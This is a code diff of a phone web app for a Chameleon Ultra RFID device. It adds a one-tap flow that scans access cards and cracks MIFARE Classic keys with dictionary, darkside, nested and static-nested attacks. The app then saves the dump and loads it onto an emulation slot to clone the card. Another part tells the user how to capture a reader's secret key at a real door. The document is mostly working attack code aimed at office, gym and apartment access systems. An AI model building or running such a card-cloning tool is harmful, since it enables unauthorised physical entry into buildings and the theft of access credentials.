@@ -171,6 +171,19 @@
   .spin{width:16px;height:16px;border:2px solid rgba(255,255,255,.3);border-top-color:#fff;border-radius:50%;animation:sp .7s linear infinite;}
   @keyframes sp{to{transform:rotate(360deg);}}
   .busyline{display:flex;align-items:center;gap:10px;color:var(--muted);font-size:14px;margin-top:12px;}
+
+  /* progress bar */
+  .prog{margin-top:18px;display:none;}
+  .prog.show{display:block;animation:fade .4s var(--ease);}
+  .prog .track{height:12px;border-radius:999px;background:var(--surface-3);overflow:hidden;border:1px solid var(--line);position:relative;}
+  .prog .fill{height:100%;width:0%;border-radius:999px;background:linear-gradient(90deg,var(--accent-2),var(--accent));
+    box-shadow:0 0 14px rgba(52,217,160,.55);transition:width .55s var(--ease);}
+  .prog.indet .fill{width:38%;animation:indet 1.25s var(--ease) infinite;box-shadow:0 0 14px rgba(52,217,160,.55);}
+  @keyframes indet{0%{transform:translateX(-120%);}100%{transform:translateX(330%);}}
+  .prog .plabel{display:flex;justify-content:space-between;gap:12px;margin-top:11px;font-size:14px;color:var(--muted);line-height:1.4;}
+  .prog .ppct{font-weight:700;color:var(--text);font-variant-numeric:tabular-nums;flex:0 0 auto;}
+  .bigpick{padding:18px;font-size:17px;}
+  .bigpick .btn-ic{width:34px;height:34px;}
   @media (prefers-reduced-motion: reduce){*{animation:none!important;transition:none!important;}}
 </style>
 </head>
@@ -244,14 +257,26 @@
   <!-- READ -->
   <section class="view" id="view-read">
     <div class="shell reveal"><div class="core">
-      <span class="eyebrow">Reader</span>
-      <h2 style="font-family:'Space Grotesk';font-size:20px;margin:4px 0 2px;">Read a card</h2>
-      <p class="hint" style="margin-top:4px;">Hold the card on the far end of the device (away from the cable) and tap. Slide it slowly if nothing shows.</p>
-      <button class="big" id="readBtn" style="margin-top:14px;">
-        <span>Scan now</span><span class="btn-ic"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2" stroke-linecap="round"><path d="M5 12h14M13 6l6 6-6 6"/></svg></span>
+      <span class="eyebrow">Tap a card</span>
+      <h2 style="font-family:'Space Grotesk';font-size:20px;margin:4px 0 6px;">Hold the card on the far end of the stick</h2>
+      <p class="hint" style="margin:0 0 4px;">The far end is away from the cable. Then pick one:</p>
+
+      <button class="big bigpick" id="crackSaveBtn" style="margin-top:16px;">
+        <span>🔓 Crack &amp; Save</span>
+        <span class="btn-ic"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2" stroke-linecap="round"><path d="M5 12h14M13 6l6 6-6 6"/></svg></span>
       </button>
+      <p class="hint" style="margin:9px 2px 0;"><b>One tap, it does everything.</b> Keeps looking for the card, cracks it, then asks you to name it and drops it onto a free slot — all by itself.</p>
+
+      <button class="ghost big bigpick" id="readOnlyBtn" style="margin-top:16px;">
+        <span>👁 Just Read</span>
+      </button>
+      <p class="hint" style="margin:9px 2px 0;">Just checks the card: <b>what it is</b>, <b>how it's protected</b>, and <b>whether you've already saved it</b>. Nothing is changed or saved.</p>
+
+      <div class="prog" id="scanProg"><div class="track"><div class="fill" id="progFill"></div></div>
+        <div class="plabel"><span id="progLabel">Working…</span><span class="ppct" id="progPct"></span></div></div>
+      <button class="ghost hidden" id="stopScanBtn" style="margin-top:14px;">■ Stop looking</button>
+
       <div class="banner" id="readBanner"></div>
-      <div id="readBusy"></div>
       <div id="readResult"></div>
     </div></div>
     <div class="shell reveal"><div class="core">
@@ -265,21 +290,10 @@
       <div class="banner" id="eraseBanner"></div>
       <div id="eraseBusy"></div>
     </div></div>
-    <div class="shell reveal hidden" id="mfBox"><div class="core">
-      <span class="eyebrow">Tap card</span>
-      <h2 style="font-family:'Space Grotesk';font-size:18px;margin:4px 0 2px;">Read this card</h2>
-      <p class="hint" style="margin-top:4px;">First it tries the common codes and reads everything it can. If some parts are locked with a custom code, the “Crack” button appears.</p>
-      <button class="ghost big" id="mfDumpBtn" style="margin-top:12px;">Read this card</button>
-      <div class="banner" id="mfBanner"></div>
-      <div id="mfBusy"></div>
-      <button class="hidden" id="mfCrackBtn" style="margin-top:12px;"><span>🔓 Crack this card’s code</span></button>
-      <pre class="dump hidden" id="mfDump"></pre>
-      <button class="hidden" id="mfSaveBtn" style="margin-top:10px;">Save this card</button>
-    </div></div>
     <div class="shell reveal"><div class="core">
       <span class="eyebrow">Backup trick · rarely needed</span>
       <h2 style="font-family:'Space Grotesk';font-size:18px;margin:4px 0 2px;">Steal a card’s code from its door</h2>
-      <p class="hint" style="margin-top:4px;">Only for a stubborn card that <b>“Crack this card’s code” couldn’t open.</b> This does <b>NOT</b> unlock the door — it quietly <b>copies the secret code out of the reader</b> while the reader is talking to the stick.<br><br><b>What you do:</b><br>1️⃣ Load that card onto a slot first (so the stick pretends to be it).<br>2️⃣ Go to the <b>real door</b> and hold the stick on the reader like a card.<br>3️⃣ Tap it on the reader a few times — the reader hands over its code and the stick keeps it.<br><br><b>You need:</b> the card loaded on a slot <u>and</u> you standing at its real door. With a blank stick and no door, nothing happens. Works on everyday tap-cards (office, gym, apartment), not high-security ones.</p>
+      <p class="hint" style="margin-top:4px;">Only for a stubborn card that <b>“Crack &amp; Save” couldn’t fully open.</b> This does <b>NOT</b> unlock the door — it quietly <b>copies the secret code out of the reader</b> while the reader is talking to the stick.<br><br><b>What you do:</b><br>1️⃣ Load that card onto a slot first (so the stick pretends to be it).<br>2️⃣ Go to the <b>real door</b> and hold the stick on the reader like a card.<br>3️⃣ Tap it on the reader a few times — the reader hands over its code and the stick keeps it.<br><br><b>You need:</b> the card loaded on a slot <u>and</u> you standing at its real door. With a blank stick and no door, nothing happens. Works on everyday tap-cards (office, gym, apartment), not high-security ones.</p>
       <button class="ghost big" id="snoopBtn" style="margin-top:12px;">🪤 Capture the code at the door</button>
       <div class="banner" id="snoopBanner"></div>
     </div></div>
@@ -401,9 +415,11 @@ function busyHTML(txt){return '<div class="busyline"><span class="spin"></span><
 var busy=false;
 function setBtnBusy(btn,on,label){busy=on;if(!btn)return;if(on){btn.dataset._h=btn.innerHTML;btn.disabled=true;btn.innerHTML='<span class="spin"></span><span>'+esc(label||"Working…")+'</span>';}else{if(btn.dataset._h)btn.innerHTML=btn.dataset._h;btn.disabled=false;}}
 
-function sheet(html){$("#sheet").innerHTML=html;$("#scrim").className="scrim show";}
-function closeSheet(){$("#scrim").className="scrim";}
-$("#scrim").addEventListener("click",function(e){if(e.target===$("#scrim"))closeSheet();});
+var sheetLocked=false;
+function sheet(html,locked){$("#sheet").innerHTML=html;$("#scrim").className="scrim show";sheetLocked=!!locked;}
+function closeSheet(){$("#scrim").className="scrim";sheetLocked=false;}
+$("#scrim").addEventListener("click",function(e){if(e.target===$("#scrim")&&!sheetLocked)closeSheet();});
+function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
 
 function reveal(){var io=new IntersectionObserver(function(es){es.forEach(function(e){if(e.isIntersecting){e.target.classList.add("in");io.unobserve(e.target);}});},{threshold:.08});$$(".reveal").forEach(function(el){io.observe(el);});}
 
@@ -538,7 +554,7 @@ function renderRead(out){
     $("#saveReadBtn").onclick=function(){promptSave(lastRead);};
   }
 }
-$("#readBtn").onclick=readCard;
+/* old single "Scan now" button replaced by the two-button auto flow below */
 
 /* MIFARE dump */
 function mfDump(){
@@ -576,8 +592,7 @@ function mfDump(){
   }catch(e){var f=friendly(e);banner($("#mfBanner"),"bad",f||"Read failed — see log.");log("mfdump "+(e&&e.message));}
   finally{setBtnBusy(btn,false);$("#mfBusy").innerHTML="";}})();
 }
-$("#mfDumpBtn").onclick=mfDump;
-$("#mfSaveBtn").onclick=function(){promptSave({freq:"HF",kind:"mfclassic",mfclassic:{uid:lastMf.uid,atqa:lastMf.atqa,sak:lastMf.sak,size:lastMf.size,blocks:lastMf.blocks},label:"MIFARE "+lastMf.size+" "+lastMf.uid});};
+/* old manual mfDump / mfSave buttons replaced by the two-button auto flow */
 
 /* ---------- CRACK THE CODE (dictionary → darkside → nested) ---------- */
 function trailerBlk(s){return s<32?s*4+3:128+(s-32)*16+15;}
@@ -660,7 +675,217 @@ function crackCard(btn){
   }catch(e){var f=friendly(e);banner($("#mfBanner"),"bad",f||"Cracking failed — see the log.");log("crack "+(e&&e.message));}
   finally{setBtnBusy(btn,false);$("#mfBusy").innerHTML="";}})();
 }
-$("#mfCrackBtn").onclick=function(){crackCard($("#mfCrackBtn"));};
+/* old manual crack button replaced by crackAuto() in the two-button flow */
+
+/* ================= TWO-BUTTON AUTO FLOW: READ  &  CRACK & SAVE ================= */
+var scanStop=false;
+function showProg(indet,label){var p=$("#scanProg");p.className="prog show"+(indet?" indet":"");$("#progLabel").textContent=label||"";$("#progFill").style.width=indet?"":"0%";$("#progPct").textContent="";}
+function setProg(pct,label){var p=$("#scanProg");p.className="prog show";pct=Math.max(0,Math.min(100,pct));$("#progFill").style.width=pct+"%";$("#progPct").textContent=Math.round(pct)+"%";if(label!=null)$("#progLabel").textContent=label;}
+function hideProg(){$("#scanProg").className="prog";}
+
+/* one scan attempt → normalized descriptor, or null if nothing on the antenna */
+async function scanOnce(){
+  await ensureReader();
+  try{var h=await ultra.cmdHidProxScan();if(h){var fmt=en(HidProxFormat,h.format)||("fmt "+h.format);
+    return {freq:"LF",kind:"hidprox",typeLabel:"HID Prox · 125 kHz",protection:"Open — easy to copy",prot:"good",
+      rows:[["Format",fmt],["Facility",h.fc],["Card #",h.cn]],
+      save:{freq:"LF",kind:"hidprox",hidprox:{format:h.format,fc:h.fc,cn:h.cn},label:"HID "+h.fc+"/"+h.cn}};}}catch(e){var a=friendly(e);if(a)log("hid "+a);}
+  try{var em=await ultra.cmdEm410xScan();if(em&&em.id){var id=em.id.toString("hex").toUpperCase();
+    return {freq:"LF",kind:"em410x",typeLabel:"EM410x fob · 125 kHz",protection:"Open — easy to copy",prot:"good",
+      rows:[["ID",id]],save:{freq:"LF",kind:"em410x",em410x:{id:em.id.toString("hex")},label:"EM410x "+id}};}}catch(e){var b2=friendly(e);if(b2)log("em "+b2);}
+  try{if(ultra.cmdIoProxScan){var io=await ultra.cmdIoProxScan();if(io){
+    return {freq:"LF",kind:"ioprox",typeLabel:"ioProx · 125 kHz",protection:"Open — easy to copy",prot:"good",
+      rows:[["Facility",io.fc],["Card",io.cn]],save:{freq:"LF",kind:"ioprox",ioprox:{fc:io.fc,cn:io.cn,ver:io.ver,raw:io.raw?io.raw.toString("hex").toUpperCase():""},label:"ioProx "+io.fc+"/"+io.cn}};}}}catch(e){var c2=friendly(e);if(c2)log("io "+c2);}
+  var hf=null;try{var arr=await ultra.cmdHf14aScan();if(arr&&arr.length)hf=arr[0];}catch(e){var d2=friendly(e);if(d2)log("hf "+d2);}
+  if(hf){
+    var uid=hf.uid.toString("hex").toUpperCase(),sak=hf.sak.toString("hex").toUpperCase(),atqa=hf.atqa.toString("hex").toUpperCase(),ats=hf.ats?hf.ats.toString("hex").toUpperCase():"";
+    var rows=[["UID",uid],["SAK",sak],["ATQA",atqa]];if(ats)rows.push(["ATS",ats]);
+    var secure=/20/.test(sak);var isClassic=false;try{isClassic=await ultra.cmdMf1IsSupport();}catch(e){}
+    if(isClassic){var size=sak==="18"?"4K":sak==="09"?"Mini":"1K";
+      return {freq:"HF",kind:"mfclassic",typeLabel:"MIFARE Classic "+size+" · 13.56 MHz",protection:"Locked with secret keys — crackable",prot:"warn",
+        rows:rows,mf:{uid:uid,atqa:atqa,sak:sak,size:size},save:null};}
+    if(secure){return {freq:"HF",kind:"secure",typeLabel:"Encrypted card · 13.56 MHz",protection:"Encrypted (DESFire / SEOS / MIFARE Plus) — can’t be copied",prot:"bad",rows:rows,save:null};}
+    var ul=null;try{if(ultra.mfuDetectTagType){ul=await ultra.mfuDetectTagType();}}catch(e){}
+    if(ul!=null){var uln=en(CU.NxpMfuType||{},ul)||"Ultralight / NTAG";
+      return {freq:"HF",kind:"ultralight",typeLabel:uln.replace(/_/g," ")+" · 13.56 MHz",protection:"Open — can be saved & emulated",prot:"good",
+        rows:rows,save:{freq:"HF",kind:"ultralight",ul:{tagType:ul,uid:uid},label:uln.replace(/_/g," ")}};}
+    return {freq:"HF",kind:"hfother",typeLabel:"HF card · 13.56 MHz",protection:"Detected — can’t be copied here",prot:"bad",rows:rows,save:null};
+  }
+  return null;
+}
+
+/* ---- READ button: just identify ---- */
+function doRead(){
+  if(busy||!ultra)return;var btn=$("#readOnlyBtn");setBtnBusy(btn,true,"Reading…");
+  clearB($("#readBanner"));$("#readResult").innerHTML="";showProg(true,"Looking for a card — hold it on the far end…");
+  (async function(){try{
+    var r=await scanOnce();hideProg();
+    if(!r){banner($("#readBanner"),"warn","No card found. Press it flat on the far end (away from the cable) and try again.");return;}
+    var sig=r.save?cardSig(r.save):(r.mf?("mf:"+r.mf.uid):null);
+    var existing=sig?findBySig(sig):null;
+    renderReadInfo(r,existing);
+  }catch(e){var f=friendly(e);hideProg();banner($("#readBanner"),"bad",f||"Something went wrong — see the log.");log("read "+(e&&e.message));}
+  finally{setBtnBusy(btn,false);}})();
+}
+function renderReadInfo(r,existing){
+  var saved=existing?'<span class="chip good">✓ Already saved — “'+esc(existing.name)+'”</span>':'<span class="chip">Not saved yet</span>';
+  var h='<div class="shell" style="margin-top:14px;"><div class="core">';
+  h+='<b style="font-size:16.5px;display:block;margin-bottom:8px;">'+esc(r.typeLabel)+'</b>';
+  r.rows.forEach(function(x){h+='<div class="kv"><span class="k">'+esc(x[0])+'</span><span class="v mono">'+esc(x[1])+'</span></div>';});
+  h+='<div class="pillrow" style="margin-top:12px;"><span class="chip '+r.prot+'">'+esc(r.protection)+'</span>'+saved+'</div>';
+  if(r.save||r.mf)h+='<button id="readThenSave" style="margin-top:14px;"><span>🔓 Crack &amp; Save this</span><span class="btn-ic"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12h14M13 6l6 6-6 6"/></svg></span></button>';
+  h+='</div></div>';
+  $("#readResult").innerHTML=h;
+  var b=$("#readThenSave");if(b)b.onclick=function(){doCrackSave();};
+}
+
+/* ---- the automatic cracker: dictionary → darkside → nested (→ static nested) ---- */
+async function crackAuto(mf){
+  var sectors=mf.size==="4K"?40:mf.size==="Mini"?5:16;
+  await ensureReader();
+  var allKeys=mfKeyBufs();
+  setProg(8,"Got it — reading the card…");
+  /* 1. dictionary foothold */
+  var known=null;
+  for(var s=0;s<sectors&&!known;s++){setProg(8+(s/sectors)*17,"Trying the common keys…");var tb=trailerBlk(s);
+    for(var ai=0;ai<allKeys.length&&!known;ai++){
+      if(await keyWorks(tb,Mf1KeyType.KEY_A,allKeys[ai]))known={block:tb,key:allKeys[ai],keyType:Mf1KeyType.KEY_A};
+      else if(await keyWorks(tb,Mf1KeyType.KEY_B,allKeys[ai]))known={block:tb,key:allKeys[ai],keyType:Mf1KeyType.KEY_B};
+    }
+  }
+  /* 2. no foothold → darkside on block 0 */
+  if(!known&&ultra.cmdMf1AcquireDarkside&&Crypto1&&Crypto1.darkside){
+    showProg(true,"Working out the first key — this part can take up to a minute…");
+    try{var dkey=await Crypto1.darkside(
+      async function(attempt){var acq=await ultra.cmdMf1AcquireDarkside(0,Mf1KeyType.KEY_A,attempt===0);
+        if(acq.status===DarksideStatus.LUCKY_AUTH_OK)throw new Error("lucky");
+        if(acq.status!==DarksideStatus.OK)throw new Error("not vulnerable");return acq;},
+      async function(k){return await keyWorks(0,Mf1KeyType.KEY_A,k);});
+      known={block:0,key:dkey,keyType:Mf1KeyType.KEY_A};allKeys.push(dkey);
+    }catch(e){log("darkside "+(e&&e.message));}
+  }
+  /* 3. nested (and static nested) to get every sector's keys */
+  if(known&&ultra.cmdMf1AcquireNested&&Crypto1&&Crypto1.nested){
+    var dist=null;try{dist=await ultra.cmdMf1TestNtDistance({block:known.block,keyType:known.keyType,key:known.key});}catch(e){log("ntdist "+(e&&e.message));}
+    for(var s2=0;s2<sectors;s2++){setProg(50+(s2/sectors)*40,"Unlocking area "+(s2+1)+" of "+sectors+"…");var tb2=trailerBlk(s2);
+      for(var kt=0;kt<2;kt++){var keyType=kt===0?Mf1KeyType.KEY_A:Mf1KeyType.KEY_B;
+        var have=false;for(var ci0=0;ci0<allKeys.length;ci0++){if(await keyWorks(tb2,keyType,allKeys[ci0])){have=true;break;}}
+        if(have)continue;
+        if(dist){try{
+          var atks=await ultra.cmdMf1AcquireNested({block:known.block,keyType:known.keyType,key:known.key},{block:tb2,keyType:keyType});
+          var cands=Crypto1.nested({uid:dist.uid,dist:dist.dist,atks:atks})||[];
+          for(var ci=0;ci<cands.length;ci++){if(await keyWorks(tb2,keyType,cands[ci])){allKeys.push(cands[ci]);have=true;break;}}
+        }catch(e){log("nested s"+s2+" "+(e&&e.message));}}
+        if(have)continue;
+        /* static-nonce fallback */
+        if(ultra.cmdMf1AcquireStaticNested&&Crypto1.staticnested){try{
+          var satks=await ultra.cmdMf1AcquireStaticNested({block:known.block,keyType:known.keyType,key:known.key},{block:tb2,keyType:keyType});
+          var scands=Crypto1.staticnested({uid:satks.uid||(dist&&dist.uid),atks:satks.atks||satks})||[];
+          for(var si=0;si<scands.length;si++){if(await keyWorks(tb2,keyType,scands[si])){allKeys.push(scands[si]);break;}}
+        }catch(e){log("snested s"+s2+" "+(e&&e.message));}}
+      }
+    }
+  }
+  /* 4. read everything we can with all keys found */
+  allKeys=dedupKeys(allKeys);
+  setProg(94,"Reading the whole card…");
+  var out=await readWithKeys(sectors,allKeys);
+  setProg(100,"Done");
+  return {blocks:out.blocks,ok:out.ok,total:out.total,keysHex:allKeys.map(function(k){return k.toString("hex").toUpperCase();})};
+}
+
+/* ---- CRACK & SAVE button: fully automatic, one tap ---- */
+function doCrackSave(){
+  if(busy||!ultra)return;var btn=$("#crackSaveBtn");setBtnBusy(btn,true,"Working…");
+  clearB($("#readBanner"));$("#readResult").innerHTML="";scanStop=false;$("#stopScanBtn").classList.remove("hidden");
+  (async function(){try{
+    showProg(true,"Looking for your card — hold it flat on the far end…");
+    var r=null;while(!scanStop){r=await scanOnce();if(r)break;await sleep(600);}
+    if(!r){hideProg();$("#stopScanBtn").classList.add("hidden");banner($("#readBanner"),"info","Stopped — no card scanned.");return;}
+    if(!r.save&&!r.mf){hideProg();$("#stopScanBtn").classList.add("hidden");banner($("#readBanner"),"warn",esc(r.typeLabel)+" — this type can’t be copied, so there’s nothing to save.");return;}
+    var saveCard=null,mac=null;
+    if(r.mf){var res=await crackAuto(r.mf);
+      saveCard={freq:"HF",kind:"mfclassic",mfclassic:{uid:r.mf.uid,atqa:r.mf.atqa,sak:r.mf.sak,size:r.mf.size,blocks:res.blocks},label:"MIFARE "+r.mf.size+" "+r.mf.uid};
+      if(res.ok<res.total)mac={uid:r.mf.uid,size:r.mf.size,got:res.ok,total:res.total,keys:res.keysHex};
+    } else {setProg(100,"Got it");saveCard=r.save;}
+    hideProg();$("#stopScanBtn").classList.add("hidden");
+    mandatoryName(saveCard,function(named){(async function(){try{
+      var ex=findBySig(cardSig(named));if(ex){updateCard(ex.id,named);}else{addCard(named);}
+      var slotMsg=await autoLoadFreeSlot(named);
+      if(mac){
+        if(addLaptop({uid:mac.uid,size:mac.size,reason:"needs-mac",missing:mac.total-mac.got,total:mac.total,keys:mac.keys}))renderLaptop();
+        banner($("#readBanner"),"warn",
+          "🖥️ <b>Saved “"+esc(named.name)+"”, but it needs your Mac to finish.</b><br>"+
+          "Got "+mac.got+" of "+mac.total+" blocks here. The rest use a tougher lock (<i>hardnested</i>) only the Mac can crack. It’s on your <b>🖥️ Laptop to-do</b> below.<br><br>"+
+          "<b>Take to the Mac:</b> the Chameleon, <b>this actual card</b>, and <b>KEEP the USB cable</b> — you plug the stick into the Mac with it. You can unplug from your phone now.<br><br>"+slotMsg);
+        toast("Saved — needs the Mac to finish","warn");
+      } else {
+        banner($("#readBanner"),"good","🎉 <b>Done — “"+esc(named.name)+"” cracked and saved!</b><br>"+slotMsg);
+        toast("Done ✓","good");
+      }
+      renderCards();
+    }catch(e){banner($("#readBanner"),"bad","Saved the card, but couldn’t finish loading a slot — see the log.");log("save step "+(e&&e.message));}})();});
+  }catch(e){var f=friendly(e);hideProg();$("#stopScanBtn").classList.add("hidden");banner($("#readBanner"),"bad",f||"Something went wrong — see the log.");log("cracksave "+(e&&e.message));}
+  finally{setBtnBusy(btn,false);}})();
+}
+
+/* mandatory name sheet (can't be dismissed without a name) */
+function mandatoryName(card,cb){
+  var def=card.label||kindLabel(card)||"My card";
+  sheet('<h3>Name this card</h3><p>Type a name you’ll recognise — this is required.</p>'+
+    '<input id="cn" value="'+esc(def)+'" placeholder="e.g. Office door">'+
+    '<button id="cnOk"><span>Save &amp; put it on a slot</span></button>',true);
+  var inp=$("#cn");inp.focus();inp.select();
+  function upd(){$("#cnOk").disabled=!inp.value.trim();}
+  inp.addEventListener("input",upd);upd();
+  inp.addEventListener("keydown",function(e){if(e.key==="Enter"&&inp.value.trim())$("#cnOk").click();});
+  $("#cnOk").onclick=function(){var name=inp.value.trim();if(!name)return;var c=Object.assign({},card);c.name=name;delete c.label;closeSheet();cb(c);};
+}
+
+/* load a card into the first free slot, no UI prompts */
+async function autoLoadFreeSlot(c){
+  var needHF=(c.kind==="mfclassic"||c.kind==="ultralight");
+  var info=[];try{info=await ultra.cmdSlotGetInfo();}catch(e){}
+  var free=-1;for(var i=0;i<8;i++){var it=info[i]||{};var occ=needHF?typeName(it.hfTagType):typeName(it.lfTagType);if(!occ){free=i;break;}}
+  if(free<0)return "Your 8 slots are all full, so it’s kept in <b>My cards</b> — open it there to load it onto a slot whenever you free one up.";
+  try{await emuCore(c,free);setSlotName(free,c.name);return "Loaded onto <b>Slot "+(free+1)+"</b> and made it live — just tap the stick at the reader. ✅";}
+  catch(e){log("autoslot "+(e&&e.message));return "Saved to <b>My cards</b> (couldn’t auto-load a slot this time — open it to load one manually).";}
+}
+
+/* core emulate-to-slot logic (shared by auto-load and the manual slot picker) */
+async function emuCore(c,slotIdx){
+  var slot=slotVals[slotIdx];
+  if(c.kind==="hidprox"){await ultra.cmdSlotChangeTagType(slot,TagType.HIDProx);await ultra.cmdSlotSetEnable(slot,FreqType.LF,true);await ultra.cmdSlotSetActive(slot);await ultra.cmdHidProxSetEmu({format:c.hidprox.format,fc:c.hidprox.fc,cn:c.hidprox.cn});}
+  else if(c.kind==="em410x"){await ultra.cmdSlotChangeTagType(slot,TagType.EM410X);await ultra.cmdSlotSetEnable(slot,FreqType.LF,true);await ultra.cmdSlotSetActive(slot);await ultra.cmdEm410xSetEmuId(Buffer.from(c.em410x.id,"hex"));}
+  else if(c.kind==="ioprox"&&ultra.cmdIoProxSetEmu){await ultra.cmdSlotChangeTagType(slot,TagType.ioProx);await ultra.cmdSlotSetEnable(slot,FreqType.LF,true);await ultra.cmdSlotSetActive(slot);await ultra.cmdIoProxSetEmu({fc:c.ioprox.fc,cn:c.ioprox.cn});}
+  else if(c.kind==="mfclassic"){var tt=c.mfclassic.size==="4K"?TagType.MIFARE_4096:c.mfclassic.size==="Mini"?TagType.MIFARE_Mini:TagType.MIFARE_1024;
+    await ultra.cmdSlotChangeTagType(slot,tt);await ultra.cmdSlotSetEnable(slot,FreqType.HF,true);await ultra.cmdSlotSetActive(slot);
+    await ultra.cmdHf14aSetAntiCollData({uid:Buffer.from(c.mfclassic.uid,"hex"),atqa:Buffer.from(c.mfclassic.atqa,"hex"),sak:Buffer.from(c.mfclassic.sak,"hex")});
+    var mblocks=c.mfclassic.blocks||[];var mfull=Buffer.from(mblocks.map(function(b){return /^[0-9A-Fa-f]{32}$/.test(b)?b:"00000000000000000000000000000000";}).join(""),"hex");
+    if(mfull.length)await ultra.cmdMf1EmuWriteBlock(0,mfull);}
+  else if(c.kind==="ultralight"){
+    var nxp=c.ul?c.ul.tagType:null;
+    var ULMAP={9:TagType.NTAG_213,10:TagType.NTAG_215,11:TagType.NTAG_216,1:TagType.MF0_ICU1,2:TagType.MF0_ICU2,3:TagType.MF0_UL11,4:TagType.MF0_UL21,6:TagType.NTAG_213,7:TagType.NTAG_210,8:TagType.NTAG_212};
+    var utt=ULMAP[nxp]||TagType.NTAG_215;
+    await ultra.cmdSlotChangeTagType(slot,utt);await ultra.cmdSlotSetEnable(slot,FreqType.HF,true);await ultra.cmdSlotSetActive(slot);
+    var uhex=(c.ul&&c.ul.uid?c.ul.uid:"").replace(/[^0-9A-Fa-f]/g,"");
+    if(uhex.length===14||uhex.length===8){var uid=Buffer.from(uhex,"hex");
+      await ultra.cmdHf14aSetAntiCollData({uid:uid,atqa:Buffer.from("4400","hex"),sak:Buffer.from("00","hex")});
+      if(uid.length===7&&ultra.cmdMfuWriteEmuPage){var pg=Buffer.alloc(12);
+        pg[0]=uid[0];pg[1]=uid[1];pg[2]=uid[2];pg[3]=0x88^uid[0]^uid[1]^uid[2];
+        pg[4]=uid[3];pg[5]=uid[4];pg[6]=uid[5];pg[7]=uid[6];
+        pg[8]=uid[3]^uid[4]^uid[5]^uid[6];pg[9]=0x48;pg[10]=0x00;pg[11]=0x00;
+        try{await ultra.cmdMfuWriteEmuPage(0,pg);}catch(e){log("mfu pages: "+(e&&e.message));}}
+    } else {throw new Error("This saved card has no UID to emulate.");}}
+  else{throw new Error("This card type can’t be emulated here.");}
+  try{await ultra.cmdSlotSaveSettings();}catch(e){}
+  try{await ultra.cmdChangeDeviceMode(DeviceMode.TAG);devMode=DeviceMode.TAG;}catch(e){}
+}
+
+/* bindings for the two main buttons + stop */
+var _roB=$("#readOnlyBtn");if(_roB)_roB.onclick=doRead;
+var _csB=$("#crackSaveBtn");if(_csB)_csB.onclick=doCrackSave;
+var _ssB=$("#stopScanBtn");if(_ssB)_ssB.onclick=function(){scanStop=true;};
 
 /* ---------- GET THE CODE FROM THE DOOR (mfkey32) ---------- */
 function startSnoop(){
@@ -748,7 +973,7 @@ function renderLaptop(){
       '<button class="ghost sm" data-done="'+t.id+'" style="width:auto;">Done</button></div>';
   }).join("");
   host.innerHTML='<h2 class="sec" style="color:var(--warn)">🖥️ Laptop to-do</h2>'+
-    '<div class="shell"><div class="core"><p class="hint" style="margin:0 0 12px;">These cards are locked with a custom code. <b>Try cracking them on your phone first:</b> go to Read → scan the card → tap “🔓 Crack this card’s code”. If that can’t get in, the laptop can — run <span class="mono">./cu</span> on the Mac. Tap <b>Done</b> once a card is sorted.<br><br>⚠️ <b>Keep the real card</b> — cracking needs the actual card held on the Chameleon. The saved copy alone can’t be cracked.</p>'+rows+'</div></div>';
+    '<div class="shell"><div class="core"><p class="hint" style="margin:0 0 12px;">These cards are locked with a custom code. <b>Try cracking them on your phone first:</b> go to Read → hold the card on the stick → tap “🔓 Crack &amp; Save”. If that can’t get all of it, the laptop can — run <span class="mono">./cu</span> on the Mac. Tap <b>Done</b> once a card is sorted.<br><br>⚠️ <b>Keep the real card</b> — cracking needs the actual card held on the Chameleon. The saved copy alone can’t be cracked.</p>'+rows+'</div></div>';
   $$("#laptopTodo [data-done]").forEach(function(b){b.onclick=function(){removeLaptop(b.dataset.done);renderLaptop();toast("Cleared from to-do");};});
 }
 function renderCards(){
